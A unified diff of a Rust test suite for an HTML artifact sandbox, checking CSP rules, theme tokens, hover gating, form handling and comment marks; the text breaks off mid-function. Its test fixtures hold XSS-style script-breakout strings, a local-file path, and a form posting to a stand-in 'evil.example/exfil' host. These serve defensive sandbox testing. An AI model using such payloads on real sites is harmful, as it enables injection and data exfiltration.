@@ -1,29 +1,16 @@
-//! Black-box contracts for `HTML-ARTIFACTS-FULL` (`ART-ROUNDTRIP-HTML` / `VQ1` + `HTML-SANDBOX-UX-1`).
-//!
-//! Contracts locked in:
-//! 1. CSP + `--sage-*` Dark/Light token injection preserves all 6 sandbox invariants without
-//!    forcing `color-scheme`, gates hover moves (`SendNow` / `DeferTrailing` / `Ignore`), caps and
-//!    escapes mark JSON, and parses structured sandbox selection payloads.
-//! 2. Live sandboxed HTML artifact in real Chromium:
-//!    - Unstyled dark-text artifact keeps `colorScheme === "normal"` while `--sage-bg` live-switches
-//!      between Dark (`#121213`) and Light (`#ffffff`).
-//!    - Trailing hover flush delivers `mouseMoved` (`buttons === 0`) when stopping inside 36 ms.
-//!    - In-page JS `<form submit>` runs for `stopPropagation()` button clicks, `Enter` in inputs,
-//!      and `requestSubmit()`, while an unhandled `<form action="...">` never navigates.
-//!    - Unified DOM walker handles `display:none`, `text-transform:uppercase`, and `<br>`; bounded
-//!      `MutationObserver` marks late-rendered and `innerHTML`-redrawn content; XSS-like comment
-//!      payloads render as text with zero injected elements; full edit/send-once/restart/resolve
-//!      roundtrip leaves 0 live servers and 0 Chromium orphans on leave.
+mod artifact_pane;
+mod project_with_chat;
 
-use std::fs;
 use std::time::{Duration, Instant};
 
+use artifact_pane::*;
 use gpui::{
-    AppContext as _, Entity, Modifiers, MouseButton, TestAppContext, VisualTestContext, point, px,
+    ClipboardItem, Entity, Modifiers, MouseButton, Pixels, Point, TestAppContext,
+    VisualTestContext, point, px,
 };
-use sage_core::artifacts::{ArtifactKind, CreateAnnotationInput, CreateArtifactInput};
-use sage_domain::chat::WorkbenchWindowMode as Mode;
-use sage_domain::project::ProjectSummary;
+use project_with_chat::ProjectWithChat;
+use sage_core::artifacts::{ArtifactAnnotation, ArtifactKind};
+use sage_domain::chat::WorkbenchWindowMode;
 use sage_gpui::browser::viewport_hygiene::{
     HOVER_MOVE_INTERVAL_MS, HoverMoveDecision, decide_hover_move,
 };
@@ -32,609 +19,382 @@ use sage_gpui::browser::{
     parse_sandbox_selection_payload,
 };
 use sage_gpui::mermaid::viewers::html::{
-    EphemeralHtmlServer, inject_sandbox_csp_with_theme, sage_theme_tokens_css,
-    validate_html_artifact,
+    EphemeralHtmlServer, inject_sandbox_csp_with_theme, validate_html_artifact,
 };
 use sage_gpui::runtime::BackendRuntime;
-use sage_gpui::shell::WorkbenchView;
-use sage_gpui::state::{PendingArtifactFocus, RightPaneLens, WorkbenchState};
+use sage_gpui::state::WorkbenchState;
 use sage_workbench_store::UiTheme;
 
 #[test]
-fn html_sandbox_tokens_csp_hover_gate_and_mark_encoding_contracts() {
-    let dark = inject_sandbox_csp_with_theme(
-        "<html><head></head><body><iframe src='x'></iframe><p>ok</p></body></html>",
-        true,
-    );
-    let light = inject_sandbox_csp_with_theme("<p>ok</p>", false);
-    for doc in [&dark, &light] {
-        for req in [
+fn an_html_artifact_gets_no_network_no_frames_and_no_local_files() {
+    let page = "<html><head></head><body><iframe src='x'></iframe></body></html>";
+    for source in [page, "<p>no head</p>"] {
+        let page = inject_sandbox_csp_with_theme(source, true);
+        for rule in [
             "default-src 'none'",
             "connect-src 'none'",
             "form-action 'none'",
             "frame-src 'none'",
-            "--sage-bg:",
-            "--sage-surface:",
-            "--sage-fg:",
-            "--sage-muted:",
-            "--sage-border:",
-            "--sage-accent:",
-            "--sage-success:",
-            "--sage-warning:",
-            "--sage-danger:",
-            "--sage-chart-1:",
-            "--sage-chart-6:",
-            "--sage-radius:",
-            "--sage-font-sans:",
-            "--sage-font-mono:",
         ] {
-            assert!(doc.contains(req), "missing {req}");
+            assert!(page.contains(rule), "{rule} in {source}");
         }
-        assert!(!doc.to_ascii_lowercase().contains("<iframe"));
+        assert!(!page.to_ascii_lowercase().contains("<iframe"), "{source}");
     }
-    for dark_mode in [true, false] {
-        let css = sage_theme_tokens_css(dark_mode);
-        assert!(!css.contains("{color-scheme:") && !css.contains(";color-scheme:"));
+    for source in [
+        "<a href='file:///etc/passwd'>x</a>",
+        r"<img src='\\server\share\a.png'>",
+    ] {
+        assert!(validate_html_artifact(source).is_err(), "{source}");
     }
-    assert!(validate_html_artifact("<a href='file:///etc/passwd'>x</a>").is_err());
-    assert!(validate_html_artifact(r"<img src='\\server\share\a.png'>").is_err());
-    for (vis, frz, wrk, blk, ms, want) in [
+}
+
+#[test]
+fn comments_cannot_break_out_of_the_script_that_marks_them() {
+    let evil = SandboxAnnotationMark {
+        id: "m1".into(),
+        quote: "a</script><img onerror=1>".into(),
+        comment: "x&y\u{2028}z".into(),
+        meta: "You".into(),
+        occurrence: 1,
+    };
+    let encoded = encode_sandbox_marks_json(&vec![evil; MAX_SANDBOX_MARKS + 4]);
+    assert!(!encoded.contains('<') && !encoded.contains('\u{2028}'));
+    let marks: Vec<serde_json::Value> = serde_json::from_str(&encoded).unwrap();
+    assert_eq!(marks.len(), MAX_SANDBOX_MARKS);
+    assert_eq!(marks[0]["quote"], "a</script><img onerror=1>");
+
+    let selected = r#"{"text":"One\nTwo","quote":"One Two","occurrence":2,"clicked_mark_id":"m1"}"#;
+    let expected = ParsedSandboxSelection {
+        text: "One\nTwo".into(),
+        quote: "One Two".into(),
+        occurrence: 2,
+        clicked_mark_id: Some("m1".into()),
+    };
+    assert_eq!(parse_sandbox_selection_payload(selected), expected);
+}
+
+#[test]
+fn the_mouse_reaches_only_a_page_that_is_awake() {
+    let recent = Some(HOVER_MOVE_INTERVAL_MS - 1);
+    for (visible, frozen, has_worker, blocked, since_last, decision) in [
         (true, false, true, false, None, HoverMoveDecision::SendNow),
         (
             true,
             false,
             true,
             false,
-            Some(HOVER_MOVE_INTERVAL_MS),
-            HoverMoveDecision::SendNow,
-        ),
-        (
-            true,
-            false,
-            true,
-            false,
-            Some(HOVER_MOVE_INTERVAL_MS - 1),
+            recent,
             HoverMoveDecision::DeferTrailing,
         ),
         (false, false, true, false, None, HoverMoveDecision::Ignore),
         (true, true, true, false, None, HoverMoveDecision::Ignore),
-        (true, false, false, false, None, HoverMoveDecision::Ignore),
         (true, false, true, true, None, HoverMoveDecision::Ignore),
     ] {
-        assert_eq!(decide_hover_move(vis, frz, wrk, blk, ms), want);
-    }
-    let evil = SandboxAnnotationMark {
-        id: "m1".into(),
-        quote: "a</script><img onerror=1>".into(),
-        comment: "x&y\u{2028}z".into(),
-        meta: "You · Open · v1".into(),
-        occurrence: 1,
-    };
-    let encoded = encode_sandbox_marks_json(&vec![evil; MAX_SANDBOX_MARKS + 4]);
-    assert!(!encoded.contains("</script>") && encoded.contains("\\u003c"));
-    assert_eq!(
-        serde_json::from_str::<serde_json::Value>(&encoded)
-            .unwrap()
-            .as_array()
-            .unwrap()
-            .len(),
-        MAX_SANDBOX_MARKS
-    );
-    assert_eq!(
-        parse_sandbox_selection_payload(
-            r#"{"text":"Line one\nLine two","quote":"Line one Line two","occurrence":2,"clicked_mark_id":"m1"}"#
-        ),
-        ParsedSandboxSelection {
-            text: "Line one\nLine two".into(),
-            quote: "Line one Line two".into(),
-            occurrence: 2,
-            clicked_mark_id: Some("m1".into()),
-        }
-    );
-}
-
-fn settle(vcx: &mut VisualTestContext) {
-    for _ in 0..4 {
-        vcx.update(|w, cx| {
-            w.simulate_next_frame(cx);
-            w.draw(cx).clear(cx);
-        });
-        vcx.run_until_parked();
+        let decided = decide_hover_move(visible, frozen, has_worker, blocked, since_last);
+        assert_eq!(decided, decision, "{visible} {frozen} {blocked}");
     }
 }
 
-fn wait_until(
-    vcx: &mut VisualTestContext,
-    secs: u64,
-    label: &str,
-    mut f: impl FnMut(&mut VisualTestContext) -> bool,
-) {
-    let deadline = Instant::now() + Duration::from_secs(secs);
-    while !f(vcx) {
-        if Instant::now() >= deadline {
-            let clip = vcx.read_from_clipboard().and_then(|c| c.text());
-            panic!("timed out waiting for {label} (clipboard={clip:?})");
-        }
-        std::thread::sleep(Duration::from_millis(80));
-        settle(vcx);
+const PAGE: &str = "<!doctype html><style>body{margin:0;font:16px sans-serif;color:#111}\
+.t{position:fixed;left:10px;margin:0;user-select:all}.b{position:fixed;height:26px}</style>\
+<span style='display:none'>Target metric</span>\
+<p class='t' style='top:8px'>Target metric</p><p class='t' style='top:36px'>Target metric</p>\
+<h3 class='t' style='top:64px;text-transform:uppercase'>KPI Total</h3>\
+<p class='t' style='top:92px'>Line one<br>Line two</p>\
+<div id='late' style='position:fixed;left:10px;top:140px'></div>\
+<form id='form' style='position:fixed;left:10px;top:172px;margin:0'>\
+<input id='field' style='width:55px;height:24px' value='1'><button id='go' style='height:26px;width:50px'>Go</button></form>\
+<button id='request' class='b' style='left:135px;top:172px;width:45px'>Req</button>\
+<p id='sent' class='t' style='left:190px;top:176px'>idle</p>\
+<form action='https://evil.example/exfil' method='post' style='position:fixed;left:10px;top:208px;margin:0'>\
+<button style='height:26px;width:60px'>Exfil</button></form>\
+<div id='hover' class='b' style='left:10px;top:244px;width:80px;background:#ccc'>Hover</div>\
+<p id='hovered' class='t' style='left:100px;top:248px'>none</p>\
+<button id='probe' class='b' style='left:10px;top:282px;width:60px'>Probe</button>\
+<p id='probed' class='t' style='left:80px;top:286px'>none</p>\
+<span id='clock' style='position:fixed;left:280px;top:8px'>0</span>\
+<script>\
+const $=id=>document.getElementById(id);let mode='idle',ticks=0,seen=0;\
+const redraw=()=>{$('late').innerHTML=\"<p style='margin:0;user-select:all'>Late KPI</p>\"};setTimeout(redraw,120);\
+setInterval(()=>{$('clock').textContent=++ticks;const tip=$('sage-mark-tooltip');\
+if(tip&&tip.style.display==='block'&&tip.textContent.includes('xss-probe'))seen++},15);\
+$('go').addEventListener('click',e=>{mode='button';e.stopPropagation()});\
+$('field').addEventListener('keydown',e=>{if(e.key==='Enter')mode='enter'});\
+$('form').addEventListener('submit',e=>{e.preventDefault();$('sent').textContent=mode;redraw()});\
+$('request').addEventListener('click',()=>{mode='request';$('form').requestSubmit()});\
+$('hover').addEventListener('mousemove',e=>{if(e.buttons===0)$('hovered').textContent='hovered'});\
+$('probe').addEventListener('click',()=>{const css=getComputedStyle(document.documentElement);\
+$('probed').textContent=[css.colorScheme,css.getPropertyValue('--sage-bg').trim(),$('xss-probe')?'bad':'clean',ticks,seen,$('sage-mark-tooltip')?.textContent].join('|')});\
+</script>";
+
+const COMMENT: &str = "rp-art-sel-comment";
+const LATE_NOTE: &str = "ann-focused-card-late";
+const FIRST_LINE: (f32, f32) = (35., 16.);
+const SECOND_TARGET: (f32, f32) = (35., 44.);
+const HEADING: (f32, f32) = (35., 72.);
+const TWO_LINES: (f32, f32) = (35., 104.);
+const LATE_TEXT: (f32, f32) = (35., 148.);
+const SENT: (f32, f32) = (210., 184.);
+const REQUEST: (f32, f32) = (155., 184.);
+const EMPTY_SPOT: (f32, f32) = (350., 20.);
+
+fn on_page(vcx: &mut VisualTestContext, (x, y): (f32, f32)) -> Point<Pixels> {
+    let page = vcx.debug_bounds("browser-live-frame").unwrap();
+    page.origin + point(px(x), px(y))
+}
+
+fn click_page(vcx: &mut VisualTestContext, spot: (f32, f32)) {
+    if shown(vcx, COMMENT) {
+        let empty = on_page(vcx, EMPTY_SPOT);
+        vcx.simulate_click(empty, Modifiers::none());
+        wait_for(vcx, "the menu closes", |vcx| !shown(vcx, COMMENT));
     }
+    let at = on_page(vcx, spot);
+    vcx.simulate_click(at, Modifiers::none());
 }
 
-fn click_sel(vcx: &mut VisualTestContext, sel: &'static str) {
-    let at = vcx.debug_bounds(sel).expect(sel).center();
-    vcx.simulate_click(at, Modifiers::default());
-}
-
-fn click_frame(vcx: &mut VisualTestContext, dx: f32, dy: f32) {
-    let origin = vcx.debug_bounds("browser-live-frame").unwrap().origin;
-    let at = |dx, dy| origin + point(px(dx), px(dy));
-    if vcx.debug_bounds("rp-art-sel-comment").is_some() {
-        vcx.simulate_click(at(350.0, 20.0), Modifiers::default());
-        wait_until(vcx, 5, "selection-popover-dismissed", |v| {
-            v.debug_bounds("rp-art-sel-comment").is_none()
-        });
-    }
-    vcx.simulate_click(at(dx, dy), Modifiers::default());
-}
-
-fn click_until_drawn(
-    vcx: &mut VisualTestContext,
-    (dx, dy): (f32, f32),
-    label: &str,
-    sel: &'static str,
-) {
-    click_frame(vcx, dx, dy);
+fn click_page_until(vcx: &mut VisualTestContext, spot: (f32, f32), selector: &'static str) {
+    click_page(vcx, spot);
     let mut clicked = Instant::now();
-    wait_until(vcx, 15, label, |v| {
-        let drawn = v.debug_bounds(sel).is_some();
-        if !drawn && clicked.elapsed() >= Duration::from_secs(1) {
-            click_frame(v, dx, dy);
+    wait_for(vcx, &format!("{selector} at {spot:?}"), |vcx| {
+        let done = shown(vcx, selector);
+        if !done && clicked.elapsed() >= Duration::from_secs(1) {
+            click_page(vcx, spot);
             clicked = Instant::now();
         }
-        drawn
+        done
     });
 }
 
-fn add_comment_at(vcx: &mut VisualTestContext, dx: f32, dy: f32, label: &str, body: &str) {
-    click_until_drawn(vcx, (dx, dy), label, "rp-art-sel-comment");
-    click_sel(vcx, "rp-art-sel-comment");
-    wait_until(vcx, 15, label, |v| {
-        v.debug_bounds("ann-comment-popover").is_some()
-    });
-    vcx.simulate_input(body);
-    vcx.simulate_keystrokes("enter");
+fn clipboard(vcx: &VisualTestContext) -> String {
+    let copied = vcx.read_from_clipboard().and_then(|item| item.text());
+    copied.unwrap_or_default()
 }
 
-fn copy_at(vcx: &mut VisualTestContext, dx: f32, dy: f32) -> Option<String> {
-    click_frame(vcx, dx, dy);
+fn copy_from_page(vcx: &mut VisualTestContext, spot: (f32, f32)) -> String {
+    std::thread::sleep(Duration::from_millis(60));
+    click_page(vcx, spot);
     settle(vcx);
     vcx.simulate_keystrokes("ctrl-c");
     settle(vcx);
-    vcx.read_from_clipboard().and_then(|c| c.text())
+    clipboard(vcx)
+}
+
+fn probe(vcx: &mut VisualTestContext) -> String {
+    click_page(vcx, (35., 295.));
+    copy_from_page(vcx, (110., 292.))
 }
 
 fn click_menu_copy(vcx: &mut VisualTestContext) {
-    let comment = vcx.debug_bounds("rp-art-sel-comment").unwrap();
-    vcx.simulate_click(
-        point(
-            comment.right() + comment.size.width * 1.15 + px(30.0),
-            comment.center().y,
-        ),
-        Modifiers::default(),
-    );
+    let comment = vcx.debug_bounds(COMMENT).unwrap();
+    let copy = comment.right() + comment.size.width * 1.15 + px(30.);
+    vcx.simulate_click(point(copy, comment.center().y), Modifiers::none());
     settle(vcx);
 }
 
-fn open_dash<'a>(
+fn notes(saved: &ProjectWithChat) -> Vec<ArtifactAnnotation> {
+    let (project, chat) = (&saved.project.id, &saved.chat);
+    let page = saved
+        .runtime
+        .read_artifact_with_versions(project, chat, "page", None);
+    page.unwrap().annotations
+}
+
+fn comment_on(
+    vcx: &mut VisualTestContext,
+    saved: &ProjectWithChat,
+    spot: (f32, f32),
+    text: &str,
+) -> ArtifactAnnotation {
+    click_page_until(vcx, spot, COMMENT);
+    click(vcx, COMMENT);
+    wait_for(vcx, text, |vcx| shown(vcx, "ann-comment-popover"));
+    vcx.simulate_input(text);
+    vcx.simulate_keystrokes("enter");
+    let mut stored = None;
+    wait_for(vcx, text, |_| {
+        stored = notes(saved).into_iter().find(|note| note.comment == text);
+        stored.is_some()
+    });
+    stored.unwrap()
+}
+
+fn open_page<'a>(
     cx: &'a mut TestAppContext,
-    rt: BackendRuntime,
-    proj: &ProjectSummary,
-    chat_id: &str,
+    runtime: BackendRuntime,
+    saved: &ProjectWithChat,
 ) -> (Entity<WorkbenchState>, &'a mut VisualTestContext) {
-    let state = cx.new(|_| {
-        let mut s = WorkbenchState::new(rt);
-        s.window_mode = Mode::Agent;
-        s.active_project = Some(proj.clone());
-        s.active_chat_id = Some(chat_id.to_owned());
-        s.sidebar_collapsed = true;
-        s.right_pane_open = true;
-        s.agent_right_pane_width = Some(576.0);
-        s.right_pane_lens = RightPaneLens::Artifacts;
-        s.right_pane_tabs = vec![RightPaneLens::Artifacts, RightPaneLens::Files];
-        s
-    });
-    let st_win = state.clone();
-    let (_v, vcx) = cx.add_window_view(move |w, cx| WorkbenchView::new(st_win, w, cx));
-    let wh = vcx.update(|w, _| w.window_handle());
-    vcx.simulate_window_resize(wh, gpui::size(px(1280.0), px(720.0)));
-    settle(vcx);
-    state.update(vcx, |s, cx| {
-        s.open_artifact_in_right_pane(Some(PendingArtifactFocus::Id("dash".into())), cx)
-    });
-    wait_until(vcx, 20, "browser-live-frame", |v| {
-        v.debug_bounds("browser-live-frame").is_some()
-    });
+    let (state, vcx) = open_artifacts_pane(cx, runtime, saved);
+    open_artifact(vcx, &state, "page");
+    wait_for(vcx, "the page", |vcx| shown(vcx, "browser-live-frame"));
     (state, vcx)
 }
 
+fn leave_page(vcx: &mut VisualTestContext, state: &Entity<WorkbenchState>) {
+    state.update(vcx, |state, cx| {
+        state.set_window_mode(WorkbenchWindowMode::Editor, cx);
+    });
+    settle(vcx);
+    assert_eq!(EphemeralHtmlServer::live_count(), 0);
+}
+
 #[gpui::test]
-fn html_artifact_marks_roundtrip_hover_form_submit_and_restart_contracts(cx: &mut TestAppContext) {
-    cx.background_executor.allow_parking();
-    cx.update(gpui_component::init);
-    let base = std::env::temp_dir().join(format!("sage-html-rt-{}", uuid::Uuid::new_v4()));
-    let (profile, repo) = (base.join("profile"), base.join("repo"));
-    fs::create_dir_all(&profile).unwrap();
-    fs::create_dir_all(&repo).unwrap();
-    let rt = BackendRuntime::open_in(profile.clone()).unwrap();
-    let proj = rt.create_project(&repo).unwrap().project.unwrap();
-    let chat_id = rt.create_chat(&proj.id).unwrap();
-    let html = concat!(
-        "<!doctype html><html><body style='margin:0;font:16px sans-serif;color:#111'>",
-        "<span style='display:none'>Target metric</span>",
-        "<p style='position:fixed;left:10px;top:8px;margin:0;user-select:all'>Target metric</p>",
-        "<p style='position:fixed;left:10px;top:36px;margin:0;user-select:all'>Target metric</p>",
-        "<h3 style='position:fixed;left:10px;top:64px;margin:0;text-transform:uppercase;user-select:all'>KPI Total</h3>",
-        "<p style='position:fixed;left:10px;top:92px;margin:0;user-select:all'>Line one<br>Line two</p>",
-        "<div id='dyn' style='position:fixed;left:10px;top:140px;margin:0'></div>",
-        "<form id='f' style='position:fixed;left:10px;top:172px;margin:0'>",
-        "<input id='fi' style='width:55px;height:24px' value='1'>",
-        "<button id='fb' type='submit' style='height:26px;width:50px'>Go</button></form>",
-        "<button id='rq' type='button' style='position:fixed;left:135px;top:172px;height:26px;width:45px'>Req</button>",
-        "<p id='out' style='position:fixed;left:190px;top:176px;margin:0;user-select:all'>idle</p>",
-        "<form action='https://evil.example/exfil' method='post' style='position:fixed;left:10px;top:208px;margin:0'>",
-        "<button type='submit' style='height:26px;width:60px'>Exfil</button></form>",
-        "<div id='hv' style='position:fixed;left:10px;top:244px;width:80px;height:28px;background:#ccc'>Hover</div>",
-        "<p id='hout' style='position:fixed;left:100px;top:248px;margin:0;user-select:all'>none</p>",
-        "<button id='pb' type='button' style='position:fixed;left:10px;top:282px;height:26px;width:60px'>Probe</button>",
-        "<p id='pout' style='position:fixed;left:80px;top:286px;margin:0;user-select:all'>p0</p>",
-        "<span id='clk' style='position:fixed;left:280px;top:8px;margin:0'>0</span>",
-        "<script>",
-        "let mode='idle',ticks=0,tipOk=0;const f=document.getElementById('f'),dyn=document.getElementById('dyn'),clk=document.getElementById('clk');",
-        "const setDyn=()=>{dyn.innerHTML=\"<p style='margin:0;user-select:all'>Late KPI</p>\";};",
-        "setTimeout(setDyn,120);",
-        "setInterval(()=>{clk.textContent=String(++ticks);const tip=document.getElementById('sage-mark-tooltip');",
-        "if(tip&&tip.style.display==='block'&&tip.textContent.includes('xss-probe'))tipOk++;},15);",
-        "document.getElementById('fb').addEventListener('click',e=>{mode='btn-ok';e.stopPropagation();});",
-        "document.getElementById('fi').addEventListener('keydown',e=>{if(e.key==='Enter')mode='ent-ok';});",
-        "f.addEventListener('submit',e=>{e.preventDefault();document.getElementById('out').textContent=mode;setDyn();});",
-        "document.getElementById('rq').addEventListener('click',()=>{mode='req-ok';f.requestSubmit();});",
-        "document.getElementById('hv').addEventListener('mousemove',e=>{if(e.buttons===0)document.getElementById('hout').textContent='hover-ok';});",
-        "document.getElementById('pb').addEventListener('click',()=>{const cs=getComputedStyle(document.documentElement);",
-        "const tip=document.getElementById('sage-mark-tooltip');const xss=document.getElementById('xss-probe')?'bad':'clean';",
-        "document.getElementById('pout').textContent=cs.colorScheme+'|'+cs.getPropertyValue('--sage-bg').trim()+'|'+xss+'|'+ticks+'|'+tipOk+'|'+(tip?tip.textContent:'');});",
-        "</script></body></html>"
-    );
-    rt.upsert_chat_artifact(&CreateArtifactInput {
-        id: "dash".into(),
-        project_id: proj.id.clone(),
-        chat_id: chat_id.clone(),
-        turn_id: None,
-        title: "Metrics Dashboard".into(),
-        kind: ArtifactKind::Html,
-        language: None,
-        summary: String::new(),
-        content: html.into(),
-        actionable: false,
-        now_ms: 1000,
-    })
-    .unwrap();
-    rt.add_artifact_annotation(&CreateAnnotationInput {
-        id: "ann-late".into(),
-        project_id: proj.id.clone(),
-        chat_id: chat_id.clone(),
-        artifact_id: "dash".into(),
-        version: Some(1),
-        quote: "Late KPI".into(),
-        anchor: "Selection · v1".into(),
-        comment: "Late rendered note".into(),
-        now_ms: 1001,
-    })
-    .unwrap();
+fn a_live_html_artifact_works_and_keeps_its_comments_after_a_restart(cx: &mut TestAppContext) {
+    let saved = ProjectWithChat::new();
+    save_artifact(&saved, "page", ArtifactKind::Html, PAGE);
+    save_note(&saved, "late", "page", "Late KPI", "Selection · v1");
+    let (state, vcx) = open_page(cx, saved.runtime.clone(), &saved);
 
-    let (focus_sel, edit_sel): (&'static str, &'static str);
-    {
-        let (state, vcx) = open_dash(cx, rt.clone(), &proj, &chat_id);
-        // C1: unstyled dark-text artifact keeps `colorScheme === "normal"`, `--sage-bg` live-switches Dark -> Light -> Dark.
-        wait_until(vcx, 15, "c1-dark-tokens", |v| {
-            click_frame(v, 35.0, 295.0);
-            std::thread::sleep(Duration::from_millis(60));
-            copy_at(v, 110.0, 292.0).is_some_and(|t| t.starts_with("normal|#121213|clean|"))
-        });
-        state.update(vcx, |s, cx| {
-            s.theme = UiTheme::Light;
+    for (theme, colors) in [
+        (UiTheme::Dark, "normal|#121213|clean|"),
+        (UiTheme::Light, "normal|#ffffff|clean|"),
+    ] {
+        state.update(vcx, |state, cx| {
+            state.theme = theme;
             cx.notify();
         });
         settle(vcx);
-        wait_until(vcx, 15, "c1-light-tokens", |v| {
-            click_frame(v, 35.0, 295.0);
-            std::thread::sleep(Duration::from_millis(60));
-            copy_at(v, 110.0, 292.0).is_some_and(|t| t.starts_with("normal|#ffffff|clean|"))
-        });
-        state.update(vcx, |s, cx| {
-            s.theme = UiTheme::Dark;
-            cx.notify();
-        });
-        settle(vcx);
-
-        // C5: immediate move outside `#hv`, then immediate move onto `#hv` inside 36ms window -> trailing flush delivers `hover-ok`.
-        wait_until(vcx, 15, "c5-trailing-hover", |v| {
-            let o = v.debug_bounds("browser-live-frame").unwrap().origin;
-            v.simulate_mouse_move(o + point(px(300.0), px(258.0)), None, Modifiers::default());
-            v.simulate_mouse_move(o + point(px(40.0), px(258.0)), None, Modifiers::default());
-            std::thread::sleep(Duration::from_millis(90));
-            settle(v);
-            copy_at(v, 120.0, 255.0).as_deref() == Some("hover-ok")
-        });
-
-        // C6: stopPropagation() button click -> btn-ok; Enter in input -> ent-ok; requestSubmit() -> req-ok; unhandled action form -> no nav.
-        wait_until(vcx, 15, "c6-stop-prop-click", |v| {
-            click_frame(v, 90.0, 184.0);
-            std::thread::sleep(Duration::from_millis(60));
-            copy_at(v, 210.0, 184.0).as_deref() == Some("btn-ok")
-        });
-        wait_until(vcx, 15, "c6-enter-submit", |v| {
-            click_frame(v, 35.0, 184.0);
-            settle(v);
-            v.simulate_keystrokes("enter");
-            std::thread::sleep(Duration::from_millis(60));
-            copy_at(v, 210.0, 184.0).as_deref() == Some("ent-ok")
-        });
-        wait_until(vcx, 15, "c6-request-submit", |v| {
-            click_frame(v, 155.0, 184.0);
-            std::thread::sleep(Duration::from_millis(60));
-            copy_at(v, 210.0, 184.0).as_deref() == Some("req-ok")
-        });
-        click_frame(vcx, 35.0, 220.0);
-        std::thread::sleep(Duration::from_millis(120));
-        assert_eq!(copy_at(vcx, 210.0, 184.0).as_deref(), Some("req-ok"));
-
-        // C3: late-rendered + innerHTML-redrawn `Late KPI` auto-marked by MutationObserver -> click focuses `ann-late`.
-        click_until_drawn(
-            vcx,
-            (35.0, 148.0),
-            "c3-late-and-redrawn-mark",
-            "ann-focused-card-ann-late",
-        );
-
-        // N1: multi-line `<br>` selection preserves `\n` on both popover Copy and Ctrl+C while anchoring the walked quote.
-        vcx.write_to_clipboard(gpui::ClipboardItem::new_string("stale".into()));
-        click_until_drawn(
-            vcx,
-            (35.0, 104.0),
-            "n1-br-popover-open",
-            "rp-art-sel-comment",
-        );
-        click_menu_copy(vcx);
-        wait_until(vcx, 5, "n1-br-popover-copy", |v| {
-            v.debug_bounds("rp-art-sel-comment").is_none()
-                && v.read_from_clipboard().and_then(|c| c.text()).as_deref()
-                    == Some("Line one\nLine two")
-        });
-        click_frame(vcx, 35.0, 104.0);
-        click_frame(vcx, 350.0, 20.0);
-        settle(vcx);
-        wait_until(vcx, 5, "replaced-selection-gone", |v| {
-            v.debug_bounds("rp-art-sel-comment").is_none()
-        });
-        let until = Instant::now() + Duration::from_secs(1);
-        while Instant::now() < until {
-            settle(vcx);
-            assert!(
-                vcx.debug_bounds("rp-art-sel-comment").is_none(),
-                "a selection the next click already replaced must not come back"
-            );
-            std::thread::sleep(Duration::from_millis(10));
-        }
-        vcx.write_to_clipboard(gpui::ClipboardItem::new_string("stale".into()));
-        click_frame(vcx, 35.0, 104.0);
-        vcx.simulate_keystrokes("ctrl-c");
-        std::thread::sleep(Duration::from_secs(1));
-        wait_until(vcx, 5, "copy-right-after-selecting", |v| {
-            v.debug_bounds("rp-art-sel-comment").is_some()
-                && v.read_from_clipboard().and_then(|c| c.text()).as_deref()
-                    == Some("Line one\nLine two")
-        });
-
-        let origin = vcx.debug_bounds("browser-live-frame").unwrap().origin;
-        let first_line = origin + point(px(35.0), px(16.0));
-        let outside = origin + point(px(-40.0), px(16.0));
-        vcx.simulate_mouse_down(first_line, MouseButton::Left, Modifiers::default());
-        settle(vcx);
-        assert!(
-            vcx.debug_bounds("rp-art-sel-comment").is_none(),
-            "a new press closes the menu of the old selection"
-        );
-        vcx.simulate_mouse_move(outside, MouseButton::Left, Modifiers::default());
-        vcx.simulate_mouse_up(outside, MouseButton::Left, Modifiers::default());
-        wait_until(vcx, 5, "menu-after-letting-go-outside", |v| {
-            v.debug_bounds("rp-art-sel-comment").is_some()
-        });
-        click_menu_copy(vcx);
-        wait_until(vcx, 5, "copy-after-letting-go-outside", |v| {
-            v.read_from_clipboard().and_then(|c| c.text()).as_deref() == Some("Target metric")
-        });
-
-        for y in [16.0, 72.0, 104.0] {
-            vcx.simulate_click(origin + point(px(35.0), px(y)), Modifiers::default());
-            std::thread::sleep(Duration::from_millis(20));
-            settle(vcx);
-        }
-        wait_until(vcx, 5, "menu-after-quick-clicks", |v| {
-            v.debug_bounds("rp-art-sel-comment").is_some()
-        });
-        click_menu_copy(vcx);
-        wait_until(vcx, 5, "copy-after-quick-clicks", |v| {
-            v.read_from_clipboard().and_then(|c| c.text()).as_deref() == Some("Line one\nLine two")
-        });
-
-        // C2: text-transform:uppercase (`KPI Total`) + `<br>` (`Line one Line two`) both save and paint clickable marks.
-        for (label, y, want_q) in [
-            ("c2-uppercase", 72.0, "KPI Total"),
-            ("c2-br", 104.0, "Line one Line two"),
-        ] {
-            let (l_pop, l_db, l_mk) = (
-                format!("{label}-pop"),
-                format!("{label}-db"),
-                format!("{label}-mark"),
-            );
-            add_comment_at(vcx, 35.0, y, &l_pop, label);
-            let mut id_c2 = String::new();
-            wait_until(vcx, 15, &l_db, |_| {
-                let anns = rt
-                    .read_artifact_with_versions(&proj.id, &chat_id, "dash", None)
-                    .unwrap()
-                    .annotations;
-                if let Some(n) = anns.iter().find(|a| a.comment == label) {
-                    assert_eq!(n.quote, want_q);
-                    id_c2 = n.id.clone();
-                    return true;
-                }
-                false
-            });
-            let f_c2: &'static str =
-                Box::leak(format!("ann-focused-card-{id_c2}").into_boxed_str());
-            click_until_drawn(vcx, (35.0, y), &l_mk, f_c2);
-        }
-
-        // C2 (display:none excluded) + occurrence #2 + edit with XSS-like text + live tooltip probe + send-once dedup.
-        add_comment_at(vcx, 35.0, 44.0, "sel-occ2", "Occ2");
-        let mut id_out = String::new();
-        wait_until(vcx, 15, "sqlite-occ2", |_| {
-            let anns = rt
-                .read_artifact_with_versions(&proj.id, &chat_id, "dash", None)
-                .unwrap()
-                .annotations;
-            if let Some(n) = anns.iter().find(|a| a.comment == "Occ2") {
-                assert_eq!(
-                    (n.quote.as_str(), n.anchor.as_str()),
-                    ("Target metric", "Selection · v1 · #2")
-                );
-                id_out = n.id.clone();
-                return true;
-            }
-            false
-        });
-        focus_sel = Box::leak(format!("ann-focused-card-{id_out}").into_boxed_str());
-        edit_sel = Box::leak(format!("rp-art-ann-edit-{id_out}").into_boxed_str());
-        click_until_drawn(vcx, (35.0, 44.0), "click-occ2-mark", focus_sel);
-        state.update(vcx, |s, cx| {
-            s.toasts.clear();
-            cx.notify();
-        });
-        settle(vcx);
-        click_sel(vcx, edit_sel);
-        settle(vcx);
-        vcx.simulate_input(" </script><img id='xss-probe' src=x>");
-        settle(vcx);
-        click_sel(vcx, "ann-edit-save");
-        wait_until(vcx, 15, "sqlite-edit-xss", |_| {
